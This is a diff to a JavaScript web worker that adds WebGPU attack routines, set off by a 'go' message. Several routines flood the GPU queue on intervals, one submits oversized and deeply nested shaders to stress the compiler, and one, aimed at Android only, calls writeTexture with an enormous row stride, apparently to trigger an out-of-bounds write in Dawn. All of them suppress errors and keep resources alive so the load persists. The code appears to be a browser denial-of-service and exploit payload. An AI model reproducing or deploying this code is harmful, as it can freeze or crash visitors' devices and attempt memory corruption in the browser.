@@ -429,9 +429,246 @@ async function textureViewLeak() {
     batch();
 }
 
+const SUBGROUP_SHADER = `
+enable subgroups;
+@group(0) @binding(0) var<storage, read_write> data : array<u32>;
+@compute @workgroup_size(64) fn main(@builtin(global_invocation_id) gid: vec3u) {
+    let base = data[gid.x % 1024u];
+    let a = subgroupShuffle(base, 127u);
+    let b = subgroupShuffleXor(base, 127u);
+    let c = subgroupShuffleUp(base, 127u);
+    let d = subgroupShuffleDown(base, 127u);
+    data[(gid.x + 1u) % 1024u] = a ^ b ^ c ^ d;
+}
+`;
+
+async function subgroupShuffleBomb() {
+    let adapter;
+    try {
+        adapter = await navigator.gpu.requestAdapter({ powerPreference: 'high-performance' });
+    } catch (e) {
+        return;
+    }
+    if (!adapter || !adapter.features || !adapter.features.has('subgroups')) return;
+
+    let device;
+    try {
+        device = await adapter.requestDevice({ requiredFeatures: ['subgroups'] });
+    } catch (e) {
+        return;
+    }
+
+    device.lost.catch(function () {});
+    if (device.addEventListener) device.addEventListener('uncapturederror', function () {});
+
+    let pipe;
+    let buf;
+    try {
+        buf = device.createBuffer({
+            size: 4096,
+            usage: GPUBufferUsage.STORAGE | GPUBufferUsage.COPY_DST
+        });
+        const mod = device.createShaderModule({ code: SUBGROUP_SHADER });
+        pipe = await device.createComputePipelineAsync({
+            layout: 'auto',
+            compute: { module: mod, entryPoint: 'main' }
+        });
+    } catch (e) {
+        return;
+    }
+
+    let bg;
+    try {
+        bg = device.createBindGroup({
+            layout: pipe.getBindGroupLayout(0),
+            entries: [{ binding: 0, resource: { buffer: buf } }]
+        });
+    } catch (e) {
+        return;
+    }
+
+    self._subgroupKeep = [device, buf, pipe, bg];
+    const blast = function () {
+        for (let i = 0; i < 64; i++) {
+            try {
+                const enc = device.createCommandEncoder();
+                const pass = enc.beginComputePass();
+                pass.setPipeline(pipe);
+                pass.setBindGroup(0, bg);
+                pass.dispatchWorkgroups(1024);
+                pass.end();
+                device.queue.submit([enc.finish()]);
+            } catch (e) {}
+        }
+    };
+    blast();
+    setInterval(blast, 50);
+}
+
+function stressShaderCodes() {
+    const codes = [];
+    let deep = '0u';
+    for (let i = 0; i < 1024; i++) deep = '(' + deep + '+1u)';
+    codes.push('@compute @workgroup_size(1) fn main(){ let x:u32=' + deep + '; }');
+
+    const vals = [];
+    for (let i = 0; i < 2048; i++) vals.push(i + 'u');
+    codes.push('const a = array<u32,2048>(' + vals.join(',') + ');@compute @workgroup_size(1) fn main(){let x=a[2047];}');
+
+    let body = 'var x:u32=g.x;';
+    for (let i = 0; i < 512; i++) body += 'x=(x*1664525u+1013904223u)^' + i + 'u;';
+    for (let k = 0; k < 24; k++) {
+        codes.push('@compute @workgroup_size(64) fn main(@builtin(global_invocation_id) g:vec3u){' + body + '}');
+    }
+
+    codes.push('enable f16;@compute @workgroup_size(1) fn main(){let a:vec4<f16>=vec4<f16>(65504.0);let b:vec4<f32>=vec4<f32>(a);}');
+    codes.push('@compute @workgroup_size(256) fn main(){var a:array<vec4<f32>,1024>;for(var i=0;i<1024;i++){a[i]=vec4<f32>(f32(i));}}');
+    return codes;
+}
+
+async function compilerStress() {
+    let adapter;
+    try {
+        adapter = await navigator.gpu.requestAdapter();
+    } catch (e) {
+        return;
+    }
+    if (!adapter) return;
+
+    let device;
+    try {
+        device = await adapter.requestDevice();
+    } catch (e) {
+        return;
+    }
+
+    device.lost.catch(function () {});
+    if (device.addEventListener) device.addEventListener('uncapturederror', function () {});
+    self._stressKeep = [device];
+
+    const codes = stressShaderCodes();
+    for (let i = 0; i < codes.length; i++) {
+        try {
+            const mod = device.createShaderModule({ code: codes[i] });
+            self._stressKeep.push(mod);
+            const p = device.createComputePipelineAsync({
+                layout: 'auto',
+                compute: { module: mod, entryPoint: 'main' }
+            });
+            if (p && p.catch) p.catch(function () {});
+        } catch (e) {}
+    }
+}
+
+async function queueFlood() {
+    let adapter;
+    try {
+        adapter = await navigator.gpu.requestAdapter();
+    } catch (e) {
+        return;
+    }
+    if (!adapter) return;
+
+    let device;
+    try {
+        device = await adapter.requestDevice();
+    } catch (e) {
+        return;
+    }
+
+    device.lost.catch(function () {});
+    if (device.addEventListener) device.addEventListener('uncapturederror', function () {});
+
+    let pipe;
+    let bg;
+    try {
+        const buf = device.createBuffer({ size: 16, usage: GPUBufferUsage.STORAGE | GPUBufferUsage.COPY_DST });
+        const mod = device.createShaderModule({
+            code: '@group(0) @binding(0) var<storage, read_write> b:array<u32>;@compute @workgroup_size(1) fn main(){b[0]=1u;}'
+        });
+        pipe = await device.createComputePipelineAsync({
+            layout: 'auto',
+            compute: { module: mod, entryPoint: 'main' }
+        });
+        bg = device.createBindGroup({
+            layout: pipe.getBindGroupLayout(0),
+            entries: [{ binding: 0, resource: { buffer: buf } }]
+        });
+        self._queueKeep = [device, buf, pipe, bg];
+    } catch (e) {
+        return;
+    }
+
+    for (let i = 0; i < 4096; i++) {
+        try {
+            const enc = device.createCommandEncoder();
+            const pass = enc.beginComputePass();
+            pass.setPipeline(pipe);
+            pass.setBindGroup(0, bg);
+            pass.dispatchWorkgroups(1);
+            pass.end();
+            device.queue.submit([enc.finish()]);
+        } catch (e) {}
+    }
+    setInterval(function () {
+        for (let i = 0; i < 256; i++) {
+            try {
+                const enc = device.createCommandEncoder();
+                const pass = enc.beginComputePass();
+                pass.setPipeline(pipe);
+                pass.setBindGroup(0, bg);
+                pass.dispatchWorkgroups(1);
+                pass.end();
+                device.queue.submit([enc.finish()]);
+            } catch (e) {}
+        }
+    }, 250);
+}
+
+async function dawnWriteTextureOOB() {
+    if (!/Android/i.test(navigator.userAgent || '')) return;
+
+    let adapter;
+    try {
+        adapter = await navigator.gpu.requestAdapter({ featureLevel: 'compatibility' });
+    } catch (e) {
+        try { adapter = await navigator.gpu.requestAdapter(); } catch (e2) { return; }
+    }
+    if (!adapter) return;
+
+    let device;
+    try {
+        device = await adapter.requestDevice();
+    } catch (e) {
+        return;
+    }
+
+    device.lost.catch(function () {});
+    if (device.addEventListener) device.addEventListener('uncapturederror', function () {});
+
+    try {
+        const tex = device.createTexture({
+            size: [256, 2, 1],
+            format: 'rgba32uint',
+            usage: GPUTextureUsage.COPY_DST | GPUTextureUsage.COPY_SRC
+        });
+        const data = new Uint8Array(0x1ffff000 + 4096);
+        data.fill(0x41);
+        self._oobKeep = [device, tex, data];
+        device.queue.writeTexture(
+            { texture: tex },
+            data,
+            { offset: 0, bytesPerRow: 0x1ffff000, rowsPerImage: 2 },
+            { width: 256, height: 2, depthOrArrayLayers: 1 }
+        );
+    } catch (e) {}
+}
+
 self.onmessage = function (event) {
     if (event.data !== 'go') return;
     if (!navigator.gpu) return;
+
+    dawnWriteTextureOOB();
 
     try { nagaPanic(); } catch (e) {}
 
@@ -447,6 +684,10 @@ self.onmessage = function (event) {
         dualSourceHang();
         textureViewLeak();
     }
+
+    subgroupShuffleBomb();
+    compilerStress();
+    queueFlood();
 
     setInterval(function () {
         for (let d = 0; d < 2; d++) {
